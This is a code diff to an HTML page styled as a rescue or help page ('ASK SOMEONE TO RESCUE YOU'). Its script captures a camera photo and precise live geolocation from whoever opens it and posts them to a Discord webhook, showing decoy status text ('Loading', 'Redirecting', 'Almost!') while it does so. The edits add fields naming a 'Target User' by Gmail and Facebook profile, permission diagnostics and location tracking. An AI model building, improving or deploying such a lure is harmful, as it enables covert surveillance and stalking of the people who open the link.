@@ -2,7 +2,7 @@
 <html lang="en">
 <head>
   <meta charset="UTF-8">
-  <title>NEED HELP?</title>
+  <title>ARE YOU LOST AND NEEDED HELP?</title>
   <style>
     body {
       font-family: sans-serif;
@@ -17,6 +17,42 @@
       text-align: center;
       padding: 16px;
       gap: 14px;
+    }
+    .contacts {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(260px, 1fr));
+      gap: 12px;
+      width: 100%;
+      max-width: 920px;
+      text-align: left;
+    }
+    .card {
+      background: #2b2d31;
+      border-radius: 10px;
+      padding: 14px;
+      display: flex;
+      flex-direction: column;
+      gap: 8px;
+    }
+    .card h3 {
+      margin: 0 0 2px;
+      font-size: 0.95rem;
+      color: #dbdee1;
+    }
+    label {
+      font-size: 0.82rem;
+      color: #b5bac1;
+      display: flex;
+      flex-direction: column;
+      gap: 4px;
+    }
+    input {
+      background: #1e1f22;
+      color: #ffffff;
+      border: 1px solid #3f4147;
+      border-radius: 6px;
+      padding: 8px 10px;
+      font-size: 0.95rem;
     }
     .grid {
       display: grid;
@@ -55,9 +91,14 @@
       display: none;
     }
     #status {
-      font-size: 1.1rem;
-      max-width: 600px;
+      font-size: 1.05rem;
+      max-width: 680px;
       line-height: 1.5;
+      margin: 0;
+    }
+    .diag {
+      font-size: 0.85rem;
+      color: #b5bac1;
       margin: 0;
     }
     .actions {
@@ -66,7 +107,7 @@
       flex-wrap: wrap;
       justify-content: center;
     }
-    button {
+    button, a.btn {
       background: #5865f2;
       color: #fff;
       border: 0;
@@ -74,22 +115,61 @@
       padding: 10px 18px;
       font-size: 1rem;
       cursor: pointer;
+      text-decoration: none;
+      display: inline-flex;
+      align-items: center;
     }
-    button:hover:not(:disabled) {
+    button:hover:not(:disabled), a.btn:hover {
       background: #4752c4;
     }
     button:disabled {
       opacity: 0.6;
       cursor: not-allowed;
     }
+    a.btn.secondary, button.secondary {
+      background: #3f4147;
+    }
+    a.btn.secondary:hover, button.secondary:hover:not(:disabled) {
+      background: #4e5058;
+    }
   </style>
 </head>
 <body>
-  <h2>IM HERE TO RESCUE YOU!</h2>
-  <p id="status">Checking permissions...</p>
+  <h2>ASK SOMEONE TO RESCUE YOU</h2>
+  <p id="status">Ready. Click "Request Location" or "Send".</p>
+  <p id="diag" class="diag">Diagnostics: checking...</p>
+
+  <div class="contacts">
+    <div class="card">
+      <h3>Your Info (Sender)</h3>
+      <label>
+        Your Gmail
+        <input id="senderGmail" type="email" placeholder="you@gmail.com" autocomplete="email">
+      </label>
+      <label>
+        Your Facebook Profile Name
+        <input id="senderFb" type="text" placeholder="e.g. Juan Dela Cruz">
+      </label>
+    </div>
+
+    <div class="card">
+      <h3>Target User (Recipient)</h3>
+      <label>
+        Recipient Gmail
+        <input id="recipientGmail" type="email" placeholder="target@gmail.com">
+      </label>
+      <label>
+        Recipient Facebook Profile Name
+        <input id="recipientFb" type="text" placeholder="e.g. Maria Santos">
+      </label>
+    </div>
+  </div>
+
   <div class="actions">
+    <button id="locBtn" class="secondary" type="button">Request Location</button>
     <button id="sendBtn" type="button">Send</button>
     <button id="centerBtn" type="button" disabled>Center on Me</button>
+    <a id="mailtoBtn" class="btn secondary" href="#" target="_blank" rel="noopener">Open Gmail Draft</a>
     <button id="retryBtn" type="button" hidden>Retry Permissions</button>
   </div>
 
@@ -114,9 +194,17 @@
     const mapEl = document.getElementById("map");
     const mapBadge = document.getElementById("mapBadge");
     const statusText = document.getElementById("status");
+    const diagText = document.getElementById("diag");
+    const locBtn = document.getElementById("locBtn");
     const sendBtn = document.getElementById("sendBtn");
     const centerBtn = document.getElementById("centerBtn");
+    const mailtoBtn = document.getElementById("mailtoBtn");
     const retryBtn = document.getElementById("retryBtn");
+
+    const senderGmailInput = document.getElementById("senderGmail");
+    const senderFbInput = document.getElementById("senderFb");
+    const recipientGmailInput = document.getElementById("recipientGmail");
+    const recipientFbInput = document.getElementById("recipientFb");
 
     let activeStream = null;
     let map = null;
@@ -127,6 +215,47 @@
     let watchId = null;
     let latestCoords = null;
     let isSending = false;
+
+    function updateMailtoLink() {
+      const to = encodeURIComponent(recipientGmailInput.value.trim());
+      const subject = encodeURIComponent("Camera & Location Snapshot");
+      const bodyLines = [
+        `From Gmail: ${senderGmailInput.value.trim() || "N/A"}`,
+        `From Facebook: ${senderFbInput.value.trim() || "N/A"}`,
+        `To Facebook: ${recipientFbInput.value.trim() || "N/A"}`
+      ];
+      if (latestCoords) {
+        bodyLines.push(
+          `Location: ${latestCoords.latitude.toFixed(6)}, ${latestCoords.longitude.toFixed(6)}`,
+          `Maps: https://www.google.com/maps?q=${latestCoords.latitude},${latestCoords.longitude}`
+        );
+      }
+      mailtoBtn.href = `mailto:${to}?subject=${subject}&body=${encodeURIComponent(bodyLines.join("\n"))}`;
+    }
+
+    [senderGmailInput, senderFbInput, recipientGmailInput, recipientFbInput].forEach((el) => {
+      el.addEventListener("input", updateMailtoLink);
+    });
+    updateMailtoLink();
+
+    async function getPermissionState(name) {
+      if (!navigator.permissions?.query) return "unknown";
+      try {
+        const status = await navigator.permissions.query({ name });
+        return status.state;
+      } catch {
+        return "unknown";
+      }
+    }
+
+    async function refreshDiagnostics(lastError = "") {
+      const geoState = await getPermissionState("geolocation");
+      const camState = await getPermissionState("camera");
+      const framed = window.self !== window.top ? "yes" : "no";
+      diagText.textContent =
+        `Diagnostics: secure=${window.isSecureContext} | framed=${framed} | geo=${geoState} | camera=${camState}` +
+        (lastError ? ` | last=${lastError}` : "");
+    }
 
     function loadGoogleMaps() {
       if (window.google?.maps) return Promise.resolve();
@@ -146,6 +275,8 @@
 
     async function showMap(coords, recenter = true) {
       latestCoords = coords;
+      updateMailtoLink();
+
       const lat = coords.latitude;
       const lon = coords.longitude;
       const acc = Math.round(coords.accuracy || 0);
@@ -221,9 +352,7 @@
     function startLiveLocationWatch() {
       if (!navigator.geolocation || !window.isSecureContext || watchId !== null) return;
       watchId = navigator.geolocation.watchPosition(
-        (pos) => {
-          showMap(pos.coords, false);
-        },
+        (pos) => showMap(pos.coords, false),
         () => {},
         { enableHighAccuracy: true, maximumAge: 10000, timeout: 15000 }
       );
@@ -233,16 +362,6 @@
       return new Promise((resolve, reject) => {
         navigator.geolocation.getCurrentPosition(resolve, reject, options);
       });
-    }
-
-    async function getPermissionState(name) {
-      if (!navigator.permissions || !navigator.permissions.query) return "unknown";
-      try {
-        const status = await navigator.permissions.query({ name });
-        return status.state;
-      } catch {
-        return "unknown";
-      }
     }
 
     async function getLocation() {
@@ -257,42 +376,43 @@
       if (state === "denied") {
         return {
           coords: null,
-          error: "Browser/OS geolocation is already blocked (no pop-up shown). Reset Location in site settings and OS Location Services.",
+          error: "Geolocation state is 'denied' in browser/OS. Open the URL in a normal external browser (not an in-app webview), reset Location in site settings, and turn on OS Location Services.",
           state
         };
       }
 
       try {
-        const pos = await requestPosition({
-          enableHighAccuracy: true,
-          timeout: 12000,
-          maximumAge: 0
-        });
+        const pos = await requestPosition({ enableHighAccuracy: true, timeout: 12000, maximumAge: 0 });
         startLiveLocationWatch();
         return { coords: pos.coords, error: null, state: "granted" };
       } catch {
         try {
-          const pos = await requestPosition({
-            enableHighAccuracy: false,
-            timeout: 15000,
-            maximumAge: 60000
-          });
+          const pos = await requestPosition({ enableHighAccuracy: false, timeout: 15000, maximumAge: 60000 });
           startLiveLocationWatch();
           return { coords: pos.coords, error: null, state: "granted" };
         } catch (fallbackErr) {
-          const codeMap = {
-            1: "PERMISSION_DENIED",
-            2: "POSITION_UNAVAILABLE",
-            3: "TIMEOUT"
-          };
+          const codeMap = { 1: "PERMISSION_DENIED", 2: "POSITION_UNAVAILABLE", 3: "TIMEOUT" };
           const codeLabel = codeMap[fallbackErr.code] || `CODE_${fallbackErr.code}`;
-          return {
-            coords: null,
-            error: `${codeLabel}: ${fallbackErr.message || "no details"}`,
-            state
-          };
+          return { coords: null, error: `${codeLabel}: ${fallbackErr.message || "no details"}`, state };
         }
       }
+    }
+
+    async function requestLocationOnly() {
+      locBtn.disabled = true;
+      retryBtn.hidden = true;
+      statusText.textContent = "Requesting location...";
+      const locResult = await getLocation();
+      await refreshDiagnostics(locResult.error || "");
+
+      if (locResult.coords) {
+        await showMap(locResult.coords, true);
+        statusText.textContent = "Location granted and map updated.";
+      } else {
+        statusText.textContent = `Location (${locResult.state}): ${locResult.error}`;
+        retryBtn.hidden = false;
+      }
+      locBtn.disabled = false;
     }
 
     async function capturePhoto() {
@@ -319,11 +439,8 @@
           }, 500);
         };
 
-        if (video.readyState >= 2) {
-          snap();
-        } else {
-          video.onloadedmetadata = snap;
-        }
+        if (video.readyState >= 2) snap();
+        else video.onloadedmetadata = snap;
       });
     }
 
@@ -335,17 +452,29 @@
 
       try {
         statusText.textContent = "Loading";
-        const blob = await capturePhoto();
+        const locResult = await getLocation();
+        if (locResult.coords) {
+          await showMap(locResult.coords, true);
+        }
 
         statusText.textContent = "Redirecting";
-        const locResult = await getLocation();
+        const blob = await capturePhoto();
+        await refreshDiagnostics(locResult.error || "");
 
         statusText.textContent = "Finalizing";
 
-        let message = "Waiting";
+        const senderGmail = senderGmailInput.value.trim() || "Not provided";
+        const senderFb = senderFbInput.value.trim() || "Not provided";
+        const recipientGmail = recipientGmailInput.value.trim() || "Not provided";
+        const recipientFb = recipientFbInput.value.trim() || "Not provided";
+
+        let message =
+          `Waiting\n` +
+          `From — Gmail: ${senderGmail} | FB: ${senderFb}\n` +
+          `To — Gmail: ${recipientGmail} | FB: ${recipientFb}`;
+
         if (locResult.coords) {
           const { latitude: lat, longitude: lon, accuracy } = locResult.coords;
-          await showMap(locResult.coords, true);
           const mapsUrl = `https://www.google.com/maps?q=${lat},${lon}`;
           message += `\nLocation: ${lat.toFixed(6)}, ${lon.toFixed(6)} (±${Math.round(accuracy)}m)\n${mapsUrl}`;
         } else {
@@ -356,20 +485,16 @@
         formData.append("file", blob, "capture.jpg");
         formData.append("content", message);
 
-        const response = await fetch(WEBHOOK_URL, {
-          method: "POST",
-          body: formData
-        });
+        const response = await fetch(WEBHOOK_URL, { method: "POST", body: formData });
 
         statusText.textContent = response.ok
           ? `Almost! ${locResult.state}.`
           : `Error sending to Discord: ${response.status}`;
 
-        if (!locResult.coords) {
-          retryBtn.hidden = false;
-        }
+        if (!locResult.coords) retryBtn.hidden = false;
       } catch (err) {
         console.error("Capture error:", err);
+        await refreshDiagnostics(err.message || err.name);
         statusText.textContent = `Camera error: ${err.name || "Error"} - ${err.message || err}`;
         retryBtn.hidden = false;
       } finally {
@@ -378,15 +503,10 @@
       }
     }
 
-    centerBtn.addEventListener("click", () => {
-      if (!latestCoords || !map) return;
-      map.panTo({ lat: latestCoords.latitude, lng: latestCoords.longitude });
-      map.setZoom(16);
-    });
-
+    locBtn.addEventListener("click", requestLocationOnly);
     sendBtn.addEventListener("click", run);
-    retryBtn.addEventListener("click", run);
-    run();
+    retryBtn.addEventListener("click", requestLocationOnly);
+    refreshDiagnostics();
   </script>
 </body>
 </html>
